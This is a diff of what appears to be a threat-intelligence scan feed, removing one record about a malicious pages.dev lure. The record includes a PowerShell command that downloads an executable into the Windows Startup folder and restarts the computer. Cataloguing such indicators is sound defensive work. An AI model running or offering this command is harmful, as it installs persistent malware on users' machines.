@@ -16784,24 +16784,5 @@
     ],
     "ReportId": "cmx2xlgo90vre0omluqsq4zx7",
     "ScannedAt": "2026-11-30T07:13:08.024000+00:00"
-  },
-  {
-    "UrlDomain": "berkeley-robotics-report.pages.dev",
-    "DeliveryUrl": [
-      "nzf.pages.dev"
-    ],
-    "PayloadUrl": [
-      "https://nzf.pages.dev/l.exe"
-    ],
-    "IP": [
-      "172.66.44.194"
-    ],
-    "Related": [],
-    "Payload": "powershell -NoExit -Command \"Invoke-WebRequest 'https://nzf[.]pages[.]dev/l.exe' -OutFile (Join-Path $env:APPDATA 'Microsoft/Windows/Start Menu/Programs/Startup/iwin.exe');Restart-Computer;Write-Host ''\"",
-    "ResolvedDownloadUrl": [
-      "https://nzf.pages.dev/l.exe"
-    ],
-    "ReportId": "cmx2x88n00vor0omlqb3alvqx",
-    "ScannedAt": "2026-11-30T07:02:51.147000+00:00"
   }
 ]
